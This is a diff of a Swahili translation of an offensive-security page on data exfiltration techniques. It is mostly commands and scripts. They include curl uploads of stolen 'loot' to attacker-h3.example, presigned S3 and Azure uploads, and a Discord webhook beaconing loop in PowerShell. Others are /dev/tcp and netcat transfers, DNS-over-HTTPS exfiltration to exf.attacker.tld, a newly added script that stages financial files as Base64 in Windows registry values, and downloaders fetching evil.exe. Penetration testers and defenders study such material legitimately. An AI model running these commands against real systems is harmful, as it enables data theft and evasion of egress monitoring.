@@ -1,19 +1,19 @@
-# Exfiltration
+# <span class="translation-source-anchor" id="exfiltration"></span>Utoroshaji wa data
 
 {{#include ../banners/hacktricks-training.md}}
 
 > [!TIP]
-> Kwa mfano kamili wa kuweka loot kwenye `C:\Users\Public` na kui-exfiltrate kwa Rclone ili kuiga nakala rudufu halali, kagua mtiririko wa kazi ulio hapa chini.
+> Kwa mfano wa mchakato mzima wa kuandaa data iliyoibwa katika `C:\Users\Public` na kuitorosha kwa kutumia Rclone ili kuiga nakala halali za akiba, pitia mtiririko wa kazi ulio hapa chini.
 
 {{#ref}}
 ../windows-hardening/windows-local-privilege-escalation/dll-hijacking/advanced-html-staged-dll-sideloading.md
 {{#endref}}
 
-## Vikoa vinavyoruhusiwa mara nyingi kwa exfiltration ya taarifa
+## <span class="translation-source-anchor" id="commonly-whitelisted-domains-to-exfiltrate-information"></span>Vikoa vinavyoruhusiwa mara nyingi ambavyo vinaweza kutumiwa kutorosha taarifa
 
-Angalia [https://lots-project.com/](https://lots-project.com/) ili kupata vikoa vinavyoruhusiwa mara nyingi na vinavyoweza kutumiwa vibaya
+Angalia [https://lots-project.com/](https://lots-project.com/) ili kupata vikoa vinavyoruhusiwa mara nyingi ambavyo vinaweza kutumiwa vibaya
 
-## Nakili\&Bandika Base64
+## <span class="translation-source-anchor" id="copypaste-base64"></span>Nakili\&Bandika Base64
 
 **Linux**
 
@@ -57,10 +57,10 @@ Start-BitsTransfer -Source $url -Destination $output
 Start-BitsTransfer -Source $url -Destination $output -Asynchronous
 ```
 
-### Kupakia faili
+### <span class="translation-source-anchor" id="upload-files"></span>Pakia faili
 
 - [**SimpleHttpServerWithFileUploads**](https://gist.github.com/UniIsland/3346170)
-- [**SimpleHttpServer inayochapisha GET na POST (pamoja na headers)**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
+- [**SimpleHttpServer inayochapisha maombi ya GET na POST (pamoja na vichwa)**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
 - Moduli ya Python [uploadserver](https://pypi.org/project/uploadserver/):
 
 ```bash
@@ -76,7 +76,7 @@ curl -X POST http://HOST/upload -H -F 'files=@file.txt'
 # curl -X POST http://HOST/upload -H -F 'files=@file.txt' -u hello:world
 ```
 
-### **HTTPS Seva**
+### <span class="translation-source-anchor" id="https-server"></span>**Seva ya HTTPS**
 
 ```python
 # from https://gist.github.com/dergachev/7028596
@@ -121,7 +121,7 @@ if __name__ == "__main__":
 
 ### HTTP/3 / QUIC
 
-Ikiwa vidhibiti vya egress vimewekwa kukagua **TCP/443** ya kawaida lakini vinaruhusu **UDP/443**, kulazimisha **HTTP/3** kunaweza kuelekeza uhamishaji kupitia **QUIC** badala ya TLS-over-TCP. Endpoint ya mshambuliaji inahitaji usaidizi wa asili wa HTTP/3 (kwa mfano, reverse proxy au endpoint ya kupakia ambayo tayari inatangaza `Alt-Svc: h3`).
+Ikiwa vidhibiti vya trafiki inayotoka vimewekwa kwa ajili ya ukaguzi wa kawaida wa **TCP/443** lakini vinaruhusu **UDP/443**, kulazimisha matumizi ya **HTTP/3** kunaweza kuhamishia uhamishaji wa data kwenye **QUIC** badala ya TLS kupitia TCP. Endpoint ya mshambuliaji inahitaji kutumia HTTP/3 moja kwa moja (kwa mfano, reverse proxy au endpoint ya kupakia ambayo tayari inatangaza `Alt-Svc: h3`).
 
 ```bash
 # Strict: fail if QUIC/H3 is not available
@@ -135,13 +135,13 @@ curl --alt-svc /tmp/altsvc.cache https://attacker-h3.example/
 curl --alt-svc /tmp/altsvc.cache -T loot.7z https://attacker-h3.example/upload
 ```
 
-Utafiti wa mwaka 2025 (QUIC-Exfil) uligundua kuwa vichwa vilivyosimbwa vya QUIC na mabadiliko ya anwani yanayobadilika yanaweza kufanya ugunduzi wa exfiltration kwenye kiwango cha firewall kuwa mgumu zaidi kuliko kupitia njia za TLS au DNS, na ukaonyesha mbinu ya anwani inayopendelewa na seva inayoficha exfiltration kama uhamishaji wa muunganisho upande wa seva.<sup>[[9]](#references)</sup>
+Karatasi ya utafiti ya mwaka 2025 (QUIC-Exfil) ilibaini kuwa vichwa vya QUIC vilivyosimbwa kwa njia fiche na mabadiliko ya anwani yanayobadilika vinaweza kufanya ugunduzi wa utoaji wa data katika kiwango cha firewall kuwa mgumu zaidi kuliko ilivyo kwa njia zinazotegemea TLS au DNS. Pia ilionyesha mbinu ya anwani inayopendelewa na seva ambayo huficha utoaji wa data kwa kuufanya uonekane kama uhamishaji wa muunganisho unaoanzishwa na seva.<sup>[[9]](#references)</sup>
 
-### Upakiaji wa object-storage uliosainiwa mapema / uliokasimiwa
+### <span class="translation-source-anchor" id="pre-signed--delegated-object-storage-uploads"></span>Upakiaji kwenye hifadhi ya vitu kwa URL zilizosainiwa mapema / kwa mamlaka iliyokabidhiwa
 
-Unapoweza kuunda au kupata **signed URL** ya muda mfupi, mhasiriwa anahitaji tu mteja wa kawaida wa HTTPS. Hii huepusha kusakinisha cloud SDKs au kutumia credentials za muda mrefu kwenye kifaa.<sup>[[8]](#references)</sup> Pia inaweza kuchanganyika na trafiki ya kawaida ya object-storage.
+Unapoweza kutengeneza au kupata **URL iliyosainiwa** ya muda mfupi, kifaa cha mwathiriwa kinahitaji tu programu ya kawaida ya HTTPS. Hii huepusha kusakinisha SDK za wingu au kuhifadhi taarifa za uthibitishaji za muda mrefu kwenye kifaa hicho.<sup>[[8]](#references)</sup> Pia, shughuli hii inaweza kuonekana kama trafiki ya kawaida ya hifadhi ya vitu.
 
-**Linux / macOS (AWS S3 `PUT` iliyosainiwa mapema)**
+**Linux / macOS (AWS S3 iliyosainiwa mapema `PUT`)**
 
 ```bash
 curl -X PUT -T loot.7z \
@@ -149,7 +149,7 @@ curl -X PUT -T loot.7z \
   'https://bucket.s3.amazonaws.com/case123/loot.7z?<presigned-query>'
 ```
 
-**Windows PowerShell (AWS S3 `PUT` iliyosainiwa mapema)**
+**Windows PowerShell (AWS S3 zilizosainiwa mapema `PUT`)**
 
 ```powershell
 Invoke-WebRequest -Method Put -InFile .\loot.7z `
@@ -157,7 +157,7 @@ Invoke-WebRequest -Method Put -InFile .\loot.7z `
   -Uri $presignedUrl
 ```
 
-**Azure Blob SAS URL**
+**URL ya SAS ya Azure Blob**
 
 ```bash
 curl -X PUT --data-binary @loot.7z \
@@ -166,15 +166,15 @@ curl -X PUT --data-binary @loot.7z \
   'https://acct.blob.core.windows.net/container/loot.7z?<sas>'
 ```
 
-Notes:
-- Pre-signed URLs / SAS tokens kwa kawaida huweka mipaka ya **path**, **HTTP method**, na **muda wa kuisha**.<sup>[[8]](#references)[[10]](#references)</sup>
+Vidokezo:
+- URL zilizotiwa saini mapema / tokeni za SAS kwa kawaida huweka mipaka kwa **path**, **mbinu ya HTTP**, na **muda wa mwisho wa matumizi**.<sup>[[8]](#references)[[10]](#references)</sup>
 - Kwa Azure Blob `Put Blob`, `x-ms-blob-type: BlockBlob` ni lazima.<sup>[[10]](#references)</sup>
-- Muundo huu hufanya kazi vizuri na `curl`, `Invoke-WebRequest`, au implant yoyote maalum inayoweza kutuma raw HTTPS `PUT`.
+- Mbinu hii hufanya kazi vizuri na `curl`, `Invoke-WebRequest`, au implant yoyote maalumu inayoweza kutuma ombi ghafi la HTTPS `PUT`.
 
 ### goshs
 
 [goshs](https://github.com/patrickhener/goshs) ni mbadala wa binary moja wa `python3 -m http.server`.<sup>[[4]](#references)</sup>
-Inaauni upload, download, WebDAV, SFTP, SMB, TLS, uthibitishaji, share links, na vipengele vya ushirikiano wa OOB (DNS, SMTP, kunasa NTLM hash).<sup>[[4]](#references)</sup>
+Inaauni upakiaji, upakuaji, WebDAV, SFTP, SMB, TLS, uthibitishaji, viungo vya kushiriki, na vipengele vya ushirikiano wa OOB (DNS, SMTP, kunasa hash ya NTLM).<sup>[[4]](#references)</sup>
 
 ```bash
 # Serve current directory on port 8000
@@ -205,16 +205,16 @@ goshs -smtp -smtp-domain [REDACTED]
 goshs -tunnel
 ```
 
-## Webhooks (Discord/Slack/Teams) kwa C2 na Utoaji wa Data
+## <span class="translation-source-anchor" id="webhooks-discordslackteams-for-c2--data-exfiltration"></span>Webhooks (Discord/Slack/Teams) kwa C2 na Utoaji wa Data
 
-Webhooks ni endpoints za HTTPS za kuandika pekee zinazokubali JSON na sehemu za faili za hiari. Kwa kawaida huruhusiwa kwenye domains za SaaS zinazoaminika na hazihitaji OAuth/API keys, hivyo kuzifanya zifae kwa beaconing isiyo na vikwazo vingi na utoaji wa data.<sup>[[5]](#references)[[6]](#references)</sup>
+Webhooks ni endpoints za HTTPS zinazotumika kutuma data pekee, zinazokubali JSON na sehemu za faili zisizo za lazima. Kwa kawaida, maombi yanayoelekezwa kwa domain za SaaS zinazoaminika huruhusiwa, na webhooks hazihitaji funguo za OAuth/API. Hilo huzifanya ziwe na manufaa kwa kutuma ishara za mara kwa mara na kutoa data bila maandalizi mengi.<sup>[[5]](#references)[[6]](#references)</sup>
 
 Mawazo muhimu:
 - Endpoint: Discord hutumia https://discord.com/api/webhooks/<id>/<token>
-- POST multipart/form-data ikiwa na sehemu inayoitwa payload_json iliyo na {"content":"..."} na sehemu za hiari za faili zinazoitwa file.
-- Muundo wa mzunguko wa operator: beacon ya mara kwa mara -> uchunguzi wa directory -> utoaji lengwa wa faili -> dump ya uchunguzi -> lala. HTTP 204 NoContent/200 OK huthibitisha uwasilishaji.
+- Tuma POST ya multipart/form-data yenye sehemu inayoitwa payload_json iliyo na {"content":"..."} na, ikihitajika, sehemu moja au zaidi za faili zinazoitwa file.
+- Muundo wa mzunguko wa mwendeshaji: kutuma ishara mara kwa mara -> kukusanya taarifa za directory -> kutoa faili zilizolengwa -> kutoa taarifa zilizokusanywa -> kusubiri. HTTP 204 NoContent/200 OK huthibitisha kuwasilishwa.
 
-PowerShell PoC (Discord):
+PoC ya PowerShell (Discord):
 
 ```powershell
 # 1) Configure webhook and optional target file
@@ -284,34 +284,58 @@ while ($true) {
 }
 ```
 
-Maelezo:
-- Mifumo inayofanana inatumika kwa majukwaa mengine ya ushirikiano (Slack/Teams) yanayotumia incoming webhooks; rekebisha URL na schema ya JSON ipasavyo.
-- Kwa uchunguzi wa DFIR wa artifacts za Discord Desktop cache na urejeshaji wa webhook/API, tazama ukurasa unaohusiana hapa chini.<sup>[[7]](#references)</sup>
+Notes:
+- Mifumo inayofanana inatumika pia kwa majukwaa mengine ya ushirikiano (Slack/Teams) yanayotumia incoming webhooks; rekebisha URL na muundo wa JSON ipasavyo.
+- Kwa uchunguzi wa DFIR wa masalia ya cache ya Discord Desktop na urejeshaji wa webhook/API, angalia ukurasa unaohusiana hapa chini.<sup>[[7]](#references)</sup>
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
-## Artifacts za registry kama njia ya kurejesha
+## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>Masalia ya sajili kama njia ya kurejesha taarifa
 
-Wakati code tayari inatekelezwa kwenye build au documentation worker na inaweza kujithibitisha kwenye package registry, registry yenyewe inaweza kuwa njia ya kurejesha. Katika mifano ya GemStuffer, payload moja ilitengeneza **gem mpya** yenye faili za majibu zilizopatikana na kujaribu kuisukuma kupitia RubyGems' `/api/v1/gems`; nyingine iliandika jibu lililopatikana kwenye `README.md`, ikaondoa loader yake ya `.yardopts`, na kujaribu kuchapisha **toleo jipya la gem hiyo hiyo**. Hii ni tofauti na hook ya wakati wa usakinishaji, na inahitaji credential halali ya uchapishaji pamoja na ufikiaji wa registry ya nje.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+Wakati msimbo tayari unatekelezwa katika worker wa ujenzi au wa nyaraka na unaweza kujithibitisha kwenye sajili ya vifurushi, sajili yenyewe inaweza kuwa njia ya kurejesha taarifa. Katika mifano ya GemStuffer, payload moja iliunda **gem mpya** yenye faili za majibu zilizochukuliwa na ikajaribu kuipakia kupitia `/api/v1/gems` ya RubyGems; nyingine iliandika jibu lililochukuliwa kwenye `README.md`, ikaondoa kipakiaji chake cha `.yardopts`, na ikajaribu kuchapisha **toleo jipya la gem hiyohiyo**. Hii ni tofauti na hook inayotekelezwa wakati wa usakinishaji, na inahitaji kitambulisho halali cha kuchapisha pamoja na ufikiaji wa sajili kupitia miunganisho ya nje.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-Lahaja ya pili ilitumia **usanidi wa webhook wa registry kama hifadhi**, si kama callback ya kutoka. Ilibana jibu kwa zlib, ikalisimba kwa Base64 salama kwa URL, ikaondoa padding, na kuligawa katika sehemu za URL zenye nambari, zisizozidi herufi 220 kila moja. Kwa key inayoruhusiwa kusimamia webhooks, `POST /api/v1/web_hooks` hupokea `gem_name` na `url`; `GET /api/v1/web_hooks.json` huorodhesha URL zilizohifadhiwa za akaunti hiyo. Sehemu zenye nambari pamoja na alama ya mwisho humwezesha msomaji aliyeidhinishwa kuunda upya data. Host ya `example.com` katika mfano ilikuwa kishikilia nafasi tu ndani ya thamani iliyohifadhiwa, si ushahidi wa endpoint ya C2 inayofanya kazi au uwasilishaji uliofanikiwa.<sup>[[13]](#references)[[14]](#references)</sup>
+Aina nyingine ilitumia **usanidi wa webhook wa sajili kama hifadhi**, si kama callback inayotumwa nje. Ilibana jibu kwa zlib, ikaliweka katika Base64 salama kwa URL, ikaondoa padding, na kuligawa katika sehemu za URL zenye nambari, kila moja ikiwa na herufi zisizozidi 220. Kwa kutumia key yenye ruhusa ya kusimamia webhooks, `POST /api/v1/web_hooks` hukubali `gem_name` na `url`; `GET /api/v1/web_hooks.json` huorodhesha URL zilizohifadhiwa kwa akaunti hiyo. Sehemu zenye nambari pamoja na alama ya mwisho humwezesha msomaji aliyeidhinishwa kuunda upya data. Host ya `example.com` katika mfano ilikuwa kishikilia nafasi tu ndani ya thamani iliyohifadhiwa, si ushahidi wa endpoint ya C2 inayofanya kazi au wa uwasilishaji uliofanikiwa.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```text
 POST /api/v1/web_hooks   gem_name=<owned-gem>&url=https://example.com/A000/<chunk>/
 GET  /api/v1/web_hooks.json   # read stored URLs using the same account's key
 ```
 
-Kwa njia ya awali ya utekelezaji wa [YARD `.yardopts`](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds), njia ya registry inaweza kutumika tu baada ya utekelezaji. `POST` iliyofaulu au artifact inayoweza kusomwa baadaye lazima ithibitishwe kando; mifano iliyotajwa inaonyesha hasa majaribio ya kuchapisha na kusajili.<sup>[[12]](#references)[[13]](#references)</sup>
+Kwa njia ya awali ya utekelezaji ya [YARD `.yardopts` ](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds), njia ya rejista ni uwezekano unaojitokeza tu baada ya utekelezaji. Mafanikio ya `POST` au artefakti inayoweza kusomwa baadaye lazima yathibitishwe kando; sampuli zilizotajwa zinaonyesha hasa majaribio ya kuchapisha na kusajili.<sup>[[12]](#references)[[13]](#references)</sup>
 
-## Rclone (uchujaji wa data kupitia cloud/object storage)
+## <span class="translation-source-anchor" id="windows-registry-values-for-staging-and-return"></span>Thamani za Rejista ya Windows kwa kuhifadhi kwa muda na kurudisha matokeo
 
-Waendeshaji wa kisasa mara nyingi **huweka loot kwenye hifadhi ya muda ya ndani**, kisha hutumia [Rclone](https://rclone.org/) kufanya uhamishaji uonekane kama kazi ya kawaida ya kuhifadhi nakala au kusawazisha. Muundo wa vitendo ni:
+Kunapokuwa na uwezo wa kutekeleza msimbo kwenye mfumo wa Windows na ruhusa ya kuandika kwenye ufunguo wa HKLM, maudhui ya faili yanaweza kuhifadhiwa kwa muda katika thamani za `REG_SZ` badala ya faili tofauti. Katika mtiririko wa kazi ulioripotiwa, PowerShell ilichagua hadi faili 40 kulingana na kiendelezi na ukubwa, ikasimba maudhui yake kwa Base64, na kuhifadhi njia asili ya kila faili pamoja na maudhui yaliyosimbwa katika thamani yenye nambari chini ya `HKLM:\SOFTWARE`. Pia iliandika thamani ya idadi. Huku ni **kuhifadhi kwa muda kwenye mfumo wa karibu**, si kutoa data kupitia rejista yenyewe; ripoti inaeleza nakala tofauti zilizotumwa kupitia SMB na upakiaji kupitia HTTP.<sup>[[15]](#references)</sup>
+
+Ripoti hiyo hiyo inaeleza jaribio tofauti la kupata vitambulisho vya ufikiaji vya nakala rudufu, lililoendeshwa kupitia DCOM/CIM na kutumia Remote Registry kurudisha matokeo kutoka `HKLM\SOFTWARE\VC31`. Matokeo ya jaribio hilo hayakujulikana. Mfano uliofupishwa hapa chini unaonyesha utaratibu wa kuhifadhi faili za fedha kwa muda, si njia hiyo ya awali ya kurudisha matokeo.<sup>[[15]](#references)</sup>
+
+```powershell
+$files = Get-ChildItem '<share>' -Recurse -File | Where-Object {
+    $_.Length -gt 0 -and $_.Length -lt 700KB -and
+    $_.Extension -match '\.(txt|csv|xls|xlsx|pdf|docx)$'
+} | Select-Object -First 40
+$n = 0
+foreach ($f in $files) {
+    $n++
+    $b64 = [Convert]::ToBase64String([IO.File]::ReadAllBytes($f.FullName))
+    if ($b64.Length -lt 900000) {
+        New-ItemProperty -Path HKLM:\SOFTWARE -Name ('FIN{0:D3}' -f $n) -Value ($f.FullName + '|' + $b64) -PropertyType String -Force | Out-Null
+    }
+}
+New-ItemProperty -Path HKLM:\SOFTWARE -Name FINCOUNT -Value $n -PropertyType String -Force | Out-Null
+```
+
+Majina ya thamani ni ya kiholela. Katika muundo huu, kaunta huongezeka **kabla** ya ukaguzi wa ukubwa uliosimbwa. Skripti iliyoripotiwa pia ilificha makosa ya uandishi. Hivyo `FINCOUNT` hurekodi faili zilizozingatiwa, si lazima thamani zilizoandikwa; angalia ni thamani zipi zipo kweli.<sup>[[15]](#references)</sup> Kwa njia tofauti ya kurejesha matokeo, angalia [upataji wa matokeo ya Impacket WMI](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval).
+
+## <span class="translation-source-anchor" id="rclone-cloudobject-storage-exfiltration"></span>Rclone (utoaji wa data kupitia hifadhi ya wingu/vitu)
+
+Waendeshaji wa kisasa mara nyingi **huandaa data walizopata kwenye mfumo wa ndani** kisha hutumia [Rclone](https://rclone.org/) kufanya uhamishaji uonekane kama kazi ya kawaida ya kuhifadhi nakala rudufu au kusawazisha. Muundo wa vitendo ni:
 
 1. Remote ya kawaida (`s3`, `webdav`, `drive`, `mega`, ...)
-2. Kifuniko cha `crypt` ili **maudhui na majina ya faili yasimbwe kwa njia fiche upande wa mteja**
-3. Kifuniko cha hiari cha `chunker` ikiwa mtoa huduma anaweka kikomo cha ukubwa wa object au unataka vipande vidogo vya kupakia
+2. Kifungashio cha `crypt` ili **maudhui na majina ya faili yasimbwe kwa njia fiche upande wa mteja**
+3. Kifungashio cha hiari cha `chunker` ikiwa mtoa huduma anaweka vikomo vya ukubwa wa vitu au unataka vipande vidogo vya kupakia
 
 ```bash
 # 1) Create the storage backend remote (interactive)
@@ -329,11 +353,11 @@ rclone copy /loot secret:$(hostname)-$(date +%F) \
 # If you created the chunker wrapper, upload to overlay:... instead
 ```
 
-Notes:
+Vidokezo:
 - `crypt` inaweza kusimba kwa njia fiche maudhui na majina ya faili.<sup>[[3]](#references)</sup>
-- `chunker` hugawanya faili kubwa bila kuonekana na kuziunganisha tena zinapopakuliwa.<sup>[[11]](#references)</sup>
-- `rclone.conf` huhifadhi siri za `crypt` katika umbo **lililofichwa**, lakini haitoi ulinzi thabiti wa data iliyohifadhiwa.<sup>[[3]](#references)</sup> Kwa shughuli za muda mfupi, tumia config maalum ya muda na uifute baadaye. Ikiwa ni lazima uiweke kwa muda mrefu, pendelea ushughulikiaji wa config iliyosimbwa kwa njia fiche (`RCLONE_CONFIG_PASS` / `--password-command`) badala ya kuacha `rclone.conf` isiyolindwa kwenye diski.<sup>[[11]](#references)</sup>
-- Ikiwa lengwa tayari linasawazisha **OneDrive**, **Google Drive**, au **Dropbox**, kunakili loot kwenye saraka inayosawazishwa kunaweza kutumia client iliyoidhinishwa tayari badala ya kuweka binary mpya ya uhamishaji.
+- `chunker` hugawa faili kubwa kwa uwazi na kuziunganisha tena zinapopakuliwa.<sup>[[11]](#references)</sup>
+- `rclone.conf` huhifadhi `crypt` siri katika umbo **lililofichwa**, si kwa ulinzi thabiti wakati zimehifadhiwa.<sup>[[3]](#references)</sup> Kwa shughuli za muda mfupi, pendelea config ya muda iliyotengwa na uiondoe baadaye. Ikiwa ni lazima uihifadhi kwa muda mrefu zaidi, pendelea kushughulikia config iliyosimbwa kwa njia fiche (`RCLONE_CONFIG_PASS` / `--password-command`) badala ya kuacha `rclone.conf` isiyolindwa kwenye diski.<sup>[[11]](#references)</sup>
+- Ikiwa kifaa lengwa tayari kinasawazisha **OneDrive**, **Google Drive**, au **Dropbox**, kunakili data iliyopatikana kwenye saraka inayosawazishwa kunaweza kutumia mteja aliyeidhinishwa tayari badala ya kuweka binary mpya ya kuhamisha data.
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/local-cloud-storage.md
@@ -341,21 +365,21 @@ Notes:
 
 ## FTP
 
-### Seva ya FTP (python)
+### <span class="translation-source-anchor" id="ftp-server-python"></span>Seva ya FTP (python)
 
 ```bash
 pip3 install pyftpdlib
 python3 -m pyftpdlib -p 21
 ```
 
-### Seva ya FTP (NodeJS)
+### <span class="translation-source-anchor" id="ftp-server-nodejs"></span>Seva ya FTP (NodeJS)
 
 ```
 sudo npm install -g ftp-srv --save
 ftp-srv ftp://0.0.0.0:9876 --root /tmp
 ```
 
-### Seva ya FTP (pure-ftp)
+### <span class="translation-source-anchor" id="ftp-server-pure-ftp"></span>Seva ya FTP (pure-ftp)
 
 ```bash
 apt-get update && apt-get install pure-ftp
@@ -375,7 +399,7 @@ chown -R ftpuser:ftpgroup /ftphome/
 /etc/init.d/pure-ftpd restart
 ```
 
-### **Windows** mteja
+### <span class="translation-source-anchor" id="windows-client"></span>Klienti ya **Windows**
 
 ```bash
 #Work well with python. With pure-ftp use fusr:ftp
@@ -399,7 +423,7 @@ kali_op2> smbserver.py -smb2support name /path/folder # Share a folder
 impacket-smbserver -smb2support -user test -password test test `pwd`
 ```
 
-Au unda smb share **kwa kutumia samba**:
+Au unda share ya smb **kwa kutumia samba**:
 
 ```bash
 apt-get install samba
@@ -427,7 +451,7 @@ WindPS-2> cd new_disk:
 ```
 
 ### goshs
-[goshs](https://github.com/patrickhener/goshs) ni mbadala wa binary moja unaotoa faili kupitia SMB na kunasa NTLM hashes kutoka kwa clients wanaounganisha.<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) ni mbadala wa programu moja ya binary inayotoa faili kupitia SMB na kunasa hash za NTLM kutoka kwa wateja wanaounganisha.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMB server with NTLM hash capture
@@ -439,7 +463,7 @@ goshs
 
 ## SCP
 
-Mshambuliaji lazima awe anaendesha SSHd.
+Mshambuliaji lazima awe na SSHd inayoendeshwa.
 
 ```bash
 scp <username>@<Attacker_IP>:<directory>/<filename>
@@ -447,7 +471,7 @@ scp <username>@<Attacker_IP>:<directory>/<filename>
 
 ## SSHFS
 
-Ikiwa mwathiriwa ana SSH, mshambuliaji anaweza kupachika saraka kutoka kwa mwathiriwa kwenye mashine yake.
+Ikiwa mhanga ana SSH, mshambuliaji anaweza kupachika saraka kutoka kwa mhanga kwenye mfumo wa mshambuliaji.
 
 ```bash
 sudo apt-get install sshfs
@@ -464,14 +488,14 @@ nc -vn <IP> 4444 < exfil_file
 
 ## /dev/tcp
 
-### Pakua faili kutoka kwa mwathiriwa
+### <span class="translation-source-anchor" id="download-file-from-victim"></span>Pakua faili kutoka kwa mwathiriwa
 
 ```bash
 nc -lvnp 80 > file #Inside attacker
 cat /path/file > /dev/tcp/10.10.10.10/80 #Inside victim
 ```
 
-### Pakia faili kwa mwathiriwa
+### <span class="translation-source-anchor" id="upload-file-to-victim"></span>Pakia faili kwa mwathiriwa
 
 ```bash
 nc -w5 -lvnp 80 < file_to_send.txt # Inside attacker
@@ -502,9 +526,9 @@ def process_packet(pkt):
 sniff(iface="tun0", prn=process_packet)
 ```
 
-## DNS over HTTPS (DoH)
+## <span class="translation-source-anchor" id="dns-over-https-doh"></span>DNS kupitia HTTPS (DoH)
 
-Ikiwa DNS ya kawaida ya UDP/53 ina kelele nyingi au imezuiwa, lakini HTTPS ya kutoka inaruhusiwa kwa upana, muundo wa kawaida wa kutoa data kwa kutumia lebo za DNS unaweza kufungwa ndani ya maombi ya **DoH** kwa resolver ya umma. Weka kila lebo chini sana ya kikomo cha DNS cha baiti 63 na utumie alfabeti salama kwa DNS kama Base32.
+Ikiwa maombi ya kawaida ya DNS kupitia UDP/53 yanazalisha kelele nyingi au yamezuiwa, lakini miunganisho ya HTTPS kwenda nje inaruhusiwa kwa kiasi kikubwa, utaratibu wa kawaida wa kuvujisha data kupitia lebo za DNS unaweza kuwekwa ndani ya maombi ya **DoH** yanayotumwa kwa kisuluhishi cha umma. Hakikisha kila lebo iko chini ya kikomo cha DNS cha baiti 63 kwa tofauti kubwa, na utumie alfabeti inayofaa kwa DNS kama Base32.
 
 ```bash
 # Encode -> split into DNS-safe labels -> send via DoH
@@ -517,13 +541,13 @@ base32 -w0 /tmp/loot.bin | tr -d '=' | tr 'A-Z' 'a-z' | fold -w32 | \
   done
 ```
 
-Kwenye authoritative DNS server ya `exf.attacker.tld`, panga queries kwa kutumia kiambishi awali cha nambari na ujenge upya mkondo wa Base32. Hii huweka usafirishaji ndani ya HTTPS hadi kwa resolver badala ya DNS ya kawaida ya UDP/53.<sup>[[2]](#references)</sup>
+Kwenye seva rasmi ya DNS ya `exf.attacker.tld`, panga maulizo kwa kiambishi awali cha nambari na uunde upya mtiririko wa Base32. Hii huweka usafirishaji ndani ya HTTPS kwenda kwa resolver badala ya DNS ya kawaida ya UDP/53.<sup>[[2]](#references)</sup>
 
-Kwa zana kamili za bidirectional DNS tunnel (`iodine`, `dnscat2`, n.k.), angalia [ukurasa wa tunneling](tunneling-and-port-forwarding.md).
+Kwa zana za handaki la DNS za mawasiliano ya pande mbili (`iodine`, `dnscat2`, n.k.), angalia [ukurasa wa handaki](tunneling-and-port-forwarding.md).
 
 ## **SMTP**
 
-Ikiwa unaweza kutuma data kwenye SMTP server, unaweza kuunda SMTP server ili kupokea data kwa kutumia python:
+Ikiwa unaweza kutuma data kwa seva ya SMTP, unaweza kuanzisha seva ya SMTP ili kupokea data kwa kutumia python:
 
 ```bash
 sudo python -m smtpd -n -c DebuggingServer :25
@@ -531,15 +555,15 @@ sudo python -m smtpd -n -c DebuggingServer :25
 
 ### goshs
 
-[goshs](https://github.com/patrickhener/goshs) inaweza kuwasha haraka seva ya SMTP ili kunasa callbacks za barua pepe wakati wa matukio ya OOB exfiltration.<sup>[[4]](#references)</sup>
+[goshs](https://github.com/patrickhener/goshs) inaweza kuanzisha kwa haraka seva ya SMTP ili kunasa majibu yanayotumwa kwa barua pepe wakati wa uhamishaji wa data nje kupitia OOB.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMTP callback server
 goshs -smtp -smtp-domain [REDACTED]
 ```
 
-Barua pepe na callbacks zilizopokelewa huonyeshwa moja kwa moja kwenye matokeo ya terminal.
-Inaweza kuunganishwa na seva ya DNS callback ili kupata ufunikaji kamili wa OOB:
+Barua pepe zilizopokelewa na miito ya kurudi huonyeshwa moja kwa moja kwenye matokeo ya terminal.
+Inaweza kuunganishwa na seva ya miito ya kurudi ya DNS ili kufunika kikamilifu OOB:
 
 ```bash
 # DNS + SMTP combined
@@ -548,9 +572,9 @@ goshs -dns -dns-ip 10.10.10.10 -smtp -smtp-domain [REDACTED]
 
 ## TFTP
 
-Kwa chaguomsingi katika XP na 2003 (katika nyingine, inahitaji kuongezwa waziwazi wakati wa usakinishaji)
+Kwa chaguo-msingi katika XP na 2003 (katika matoleo mengine, lazima iongezwe waziwazi wakati wa usakinishaji)
 
-Katika Kali, **anzisha seva ya TFTP**:
+Katika Kali, **washa seva ya TFTP**:
 
 ```bash
 #I didn't get this options working and I prefer the python option
@@ -566,7 +590,7 @@ pip install ptftpd
 ptftpd -p 69 tap0 . # ptftp -p <PORT> <IFACE> <FOLDER>
 ```
 
-Kwenye **victim**, unganisha kwenye seva ya Kali:
+Kwenye **mwathiriwa**, unganisha kwenye seva ya Kali:
 
 ```bash
 tftp -i <KALI-IP> get nc.exe
@@ -574,7 +598,7 @@ tftp -i <KALI-IP> get nc.exe
 
 ## PHP
 
-Pakua faili kwa kutumia oneliner ya PHP:
+Pakua faili kwa amri ya PHP ya mstari mmoja:
 
 ```bash
 echo "<?php file_put_contents('nameOfFile', fopen('http://192.168.1.102/file', 'r')); ?>" > down2.php
@@ -622,7 +646,7 @@ cscript wget.vbs http://10.11.0.5/evil.exe evil.exe
 
 ## Debug.exe
 
-Programu ya `debug.exe` hairuhusu tu kukagua binaries, bali pia ina **uwezo wa kuzitengeneza upya kutoka hex**. Hii inamaanisha kuwa kwa kutoa hex ya binary, `debug.exe` inaweza kuzalisha faili la binary. Hata hivyo, ni muhimu kutambua kuwa debug.exe ina **kikomo cha kuunganisha faili zenye ukubwa wa hadi kb 64**.<sup>[[1]](#references)</sup>
+Programu ya `debug.exe` hairuhusu tu kukagua faili za binary bali pia ina **uwezo wa kuziunda upya kutoka hex**. Hii inamaanisha kuwa kwa kutoa hex ya faili ya binary, `debug.exe` inaweza kutengeneza faili ya binary. Hata hivyo, ni muhimu kutambua kuwa debug.exe ina **kikomo cha kuunda faili zenye ukubwa wa hadi KB 64**.<sup>[[1]](#references)</sup>
 
